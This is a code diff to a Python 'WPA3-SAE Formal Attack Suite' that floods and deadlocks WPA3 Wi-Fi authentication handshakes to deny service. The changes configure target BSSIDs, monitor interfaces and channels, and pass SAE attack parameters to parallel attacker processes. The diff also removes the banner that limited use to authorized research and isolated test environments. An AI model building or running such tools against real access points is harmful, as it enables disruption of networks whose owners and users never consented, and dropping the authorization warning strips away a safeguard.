@@ -7,8 +7,6 @@ WPA3-SAE Formal Attack Suite (Educational/Research Edition) - v2 (Auto-Close)
 Based on: "What a Mesh: Formal Security Analysis of WPA3 SAE"
 (arXiv:2603.23352v1, Metere et al., 2026)
 Errata:   IEEE 802.11-24/0027r0-r2 & 0744r1 (Accepted Patches)
-⚠️  FOR AUTHORIZED RESEARCH & ISOLATED TEST ENVIRONMENTS ONLY
-Using this against unauthorized networks violates computer crime laws.
 ================================================================================
 ATTACKS IMPLEMENTED (Paper Sections & Errata):
 1. commit_flood                     : §VI-B (Cookie Guzzler / Anti-Clogging Bypass)
@@ -104,7 +102,7 @@ SAE_GROUP_LENGTHS = {
 # ==============================================================================
 # TARGET & ENVIRONMENT CONFIG (FILL BEFORE USE)
 # ==============================================================================
-TARGET_BSSID_6GHZ   = "AA:BB:CC:DD:EE:10"      # Replace with actual 6GHz BSSID
+TARGET_BSSID_6GHZ   = ""      # Replace with actual 6GHz BSSID
 TARGET_BSSID_5GHZ   = "AA:BB:CC:DD:EE:11"      # Replace with actual 5GHz BSSID
 TARGET_BSSID_2_4GHZ = "AA:BB:CC:DD:EE:12"      # Replace with actual 2.4GHz BSSID
 
@@ -135,29 +133,17 @@ SAE_FINITES_6GHZ = {
 
 # --- 5 GHz Band ---
 SAE_SCALARS_5GHZ = {
-    19: [
-
-    ],
-    20: [
-
-    ],
-    21: [
-
-    ],
+    19: [],
+    20: [],
+    21: [],
     22: ['INSERT_GROUP_22_SCALAR_5GHZ'],
     23: ['INSERT_GROUP_23_SCALAR_5GHZ'],
     24: ['INSERT_GROUP_24_SCALAR_5GHZ'],
 }
 SAE_FINITES_5GHZ = {
-    19: [
-      
-    ],
-    20: [
-
-    ],
-    21: [
-
-    ],
+    19: [],
+    20: [],
+    21: [],
     22: ['INSERT_GROUP_22_FINITE_5GHZ'],
     23: ['INSERT_GROUP_23_FINITE_5GHZ'],
     24: ['INSERT_GROUP_24_FINITE_5GHZ'],
@@ -165,34 +151,17 @@ SAE_FINITES_5GHZ = {
 
 # --- 2.4 GHz Band ---
 SAE_SCALARS_2_4GHZ = {
-    19: [
-
-
-    ],
-    20: [
-
-
-    
-    ],
-    21: [
-
-    
-    ],
+    19: [],
+    20: [],
+    21: [],
     22: ['INSERT_GROUP_22_SCALAR_2_4GHZ'],
     23: ['INSERT_GROUP_23_SCALAR_2_4GHZ'],
     24: ['INSERT_GROUP_24_SCALAR_2_4GHZ'],
 }
 SAE_FINITES_2_4GHZ = {
-    19: [
-
-    ],
-    20: [
-  
-    ],
-    21: [
-    
-        
-    ],
+    19: [],
+    20: [],
+    21: [],
     22: ['INSERT_GROUP_22_FINITE_2_4GHZ'],
     23: ['INSERT_GROUP_23_FINITE_2_4GHZ'],
     24: ['INSERT_GROUP_24_FINITE_2_4GHZ'],
@@ -210,10 +179,10 @@ KNOWN_STA_MACS_2_4GHZ = [
 ]
 
 # Scanner & Channel Config
-SCANNER_INTERFACE     = "wlanXmon"         # Leave empty to disable scanner or wlanXmon
+SCANNER_INTERFACE     = "wlan0mon"         # Leave empty to disable scanner or wlan0mon
 SCANNER_INTERVAL      = 2
 SCANNER_DURATION      = 45                 # Duration of a single scan cycle – how long the native scanner listens per run.
-MANUAL_CHANNEL_6GHZ   = ""                 # MANUAL CHANNEL (6GHz)
+MANUAL_CHANNEL_6GHZ   = "1"                 # MANUAL CHANNEL (6GHz)
 MANUAL_CHANNEL_5GHZ   = ""                 # MANUAL CHANNEL (5GHz)
 MANUAL_CHANNEL_2_4GHZ = ""                 # MANUAL CHANNEL (2.4GHz)
 
@@ -223,7 +192,7 @@ ADAPTER_CONFIGURATION = {
 #    "wlan6mon":  {"band": "6GHz", "attack": "group_mismatch_tiebreaker_deadlock"},
     # --- 5 GHz Band ---
 #    "wlan4mon":  {"band": "5GHz", "attack": "group_mismatch_tiebreaker_deadlock"},
-    "wlan0mon":  {"band": "5GHz", "attack": "group_mismatch_tiebreaker_deadlock"},
+    "wlan2mon":  {"band": "5GHz", "attack": "group_mismatch_tiebreaker_deadlock"},
     # --- 2.4 GHz Band ---    
 #    "wlan8mon":  {"band": "2.4GHz", "attack": "group_mismatch_tiebreaker_deadlock"},
     "wlan1mon": {"band": "2.4GHz", "attack": "group_mismatch_tiebreaker_deadlock"}         
@@ -412,6 +381,7 @@ def load_sae_file(filepath: str):
         logger.info(f"[CONFIG] Loaded external SAE parameters from {filepath}")
     except Exception as e:
         logger.error(f"[CONFIG] Failed to load SAE file '{filepath}': {e}")
+        sys.exit(1)
 
 
 def build_valid_pairs(scalars_list: list, finites_list: list, group_id: int) -> list:
@@ -713,9 +683,12 @@ def _silent_discard_callback(bssid: str, results: dict, lock_obj):
 # ==============================================================================
 def run_attacker_process(
     interface, bssid, initial_channel, band, attack_type,
-    counter, shared_channels, sae_group=None, dry_run=False
+    counter, shared_channels, sae_group=None, dry_run=False, sae_filepath=None
 ):
     """Main attacker loop inside its own process. Dynamically resolves valid groups and tracks channels."""
+    if sae_filepath:
+        load_sae_file(sae_filepath)
+
     current_channel = str(initial_channel)
     if current_channel and not set_channel_scientific(interface, current_channel, band):
         logger.warning(f"[ATTACK] {interface}: Channel setup warning on {band} Ch {current_channel}, continuing...")
@@ -1045,8 +1018,9 @@ def main():
     if os.geteuid() != 0 and not dry_run:
         sys.exit("Root required (sudo). Use --dry-run for unprivileged testing.")
 
-    if args.sae_file:
-        load_sae_file(args.sae_file)
+    sae_file = os.path.abspath(args.sae_file) if args.sae_file else None
+    if sae_file:
+        load_sae_file(sae_file)
 
     logger.info(
         "[MODE] DRY-RUN: Packets constructed but NOT transmitted."
@@ -1133,7 +1107,7 @@ def main():
                     p = Process(
                         target=run_attacker_process,
                         args=(iface, target_b, ch, band, attack, counters[iface], shared),
-                        kwargs={'dry_run': dry_run},
+                        kwargs={'dry_run': dry_run, 'sae_filepath': sae_file},
                         daemon=True
                     )
                     procs[iface] = p
